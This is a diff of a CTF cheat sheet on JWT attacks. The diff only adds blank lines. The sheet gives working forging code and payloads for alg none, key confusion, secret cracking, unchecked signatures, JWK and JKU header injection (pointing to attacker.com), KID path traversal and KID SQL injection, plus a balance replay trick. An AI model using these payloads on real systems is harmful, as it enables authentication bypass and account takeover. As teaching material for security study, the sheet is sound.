@@ -1,6 +1,7 @@
 # CTF Web - JWT & JWE Token Attacks
 
 ## Table of Contents
+
 - [Algorithm None](#algorithm-none)
 - [Algorithm Confusion (RS256 to HS256)](#algorithm-confusion-rs256-to-hs256)
 - [Weak Secret Brute-Force](#weak-secret-brute-force)
@@ -16,10 +17,13 @@ For general auth bypass, access control, and session attacks, see [auth-and-acce
 ---
 
 ## Algorithm None
+
 Remove signature, set `"alg": "none"` in header.
 
 ## Algorithm Confusion (RS256 to HS256)
+
 App accepts both RS256 and HS256, uses public key for both:
+
 ```javascript
 const jwt = require('jsonwebtoken');
 const publicKey = '-----BEGIN PUBLIC KEY-----\n...\n-----END PUBLIC KEY-----';
@@ -27,13 +31,16 @@ const token = jwt.sign({ username: 'admin' }, publicKey, { algorithm: 'HS256' })
 ```
 
 ## Weak Secret Brute-Force
+
 ```bash
 flask-unsign --decode --cookie "eyJ..."
 hashcat -m 16500 jwt.txt wordlist.txt
 ```
 
 ## Unverified Signature (Crypto-Cat)
+
 Server decodes JWT without verifying the signature. Modify payload claims and re-encode with the original (unchecked) signature:
+
 ```python
 import jwt, base64, json
 
@@ -44,10 +51,13 @@ payload['sub'] = 'administrator'
 new_payload = base64.urlsafe_b64encode(json.dumps(payload).encode()).rstrip(b'=').decode()
 forged = f"{parts[0]}.{new_payload}.{parts[2]}"
 ```
+
 **Key insight:** Some JWT libraries have separate `decode()` (no verification) and `verify()` functions. If the server uses `decode()` only, the signature is never checked.
 
 ## JWK Header Injection (Crypto-Cat)
+
 Server accepts JWK (JSON Web Key) embedded in JWT header without validation. Sign with attacker-generated RSA key, embed matching public key:
+
 ```python
 from cryptography.hazmat.primitives.asymmetric import rsa
 from cryptography.hazmat.backends import default_backend
@@ -64,10 +74,13 @@ jwk = {
 }
 forged = jwt.encode({"sub": "administrator"}, private_key, algorithm='RS256', headers={'jwk': jwk})
 ```
+
 **Key insight:** Server extracts the public key from the token itself instead of using a stored key. Attacker controls both the key and the signature.
 
 ## JKU Header Injection (Crypto-Cat)
+
 Server fetches public key from URL specified in JKU (JSON Key URL) header without URL validation:
+
 ```python
 # 1. Host JWKS at attacker-controlled URL
 jwks = {"keys": [attacker_jwk]}  # POST to webhook.site or attacker server
@@ -80,10 +93,13 @@ forged = jwt.encode(
     headers={'jku': 'https://attacker.com/.well-known/jwks.json'}
 )
 ```
+
 **Key insight:** Combines SSRF with token forgery. Server makes an outbound request to fetch the key, trusting whatever URL the token specifies.
 
 ## KID Path Traversal (Crypto-Cat)
+
 KID (Key ID) header used in file path construction for key lookup. Point to predictable file:
+
 ```python
 # /dev/null returns empty bytes -> HMAC key is empty string
 forged = jwt.encode(
@@ -93,7 +109,9 @@ forged = jwt.encode(
     headers={"kid": "../../../dev/null"}
 )
 ```
+
 **Variants:**
+
 - `../../../dev/null` → empty key
 - `../../../proc/sys/kernel/hostname` → predictable key content
 - SQL injection in KID: `' UNION SELECT 'known-secret' --` (if KID queries a database)
@@ -101,6 +119,7 @@ forged = jwt.encode(
 **Key insight:** KID is meant to select which key to use for verification. When used in file paths or SQL queries without sanitization, it becomes an injection vector.
 
 ## JWT Balance Replay (MetaShop Pattern)
+
 1. Sign up → get JWT with balance=$100 (save this JWT)
 2. Buy items → balance drops to $0
 3. Replace cookie with saved JWT (balance back to $100)
